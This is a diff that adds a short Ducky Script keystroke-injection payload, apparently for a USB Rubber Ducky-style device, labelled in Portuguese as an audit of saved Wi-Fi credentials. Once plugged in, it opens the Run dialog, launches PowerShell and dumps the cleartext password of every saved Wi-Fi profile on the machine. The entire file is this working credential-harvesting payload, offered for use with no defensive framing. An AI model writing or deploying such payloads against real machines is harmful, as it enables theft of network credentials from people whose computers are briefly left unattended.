@@ -1,0 +1,6 @@
+REM sIC mAGUS tECHNOMANCER - Auditoria de Credenciais Wi-Fi Salvas
+DELAY 1000
+GUI r
+DELAY 500
+STRING powershell -NoP -C "(netsh wlan show profiles) | Select-String '\:(.+)$' | %{$name=$_.Matches.Groups[1].Value.Trim(); $_} | %{(netsh wlan show profile name=$name key=clear)} | Select-String 'Conte|Key Content'"
+ENTER
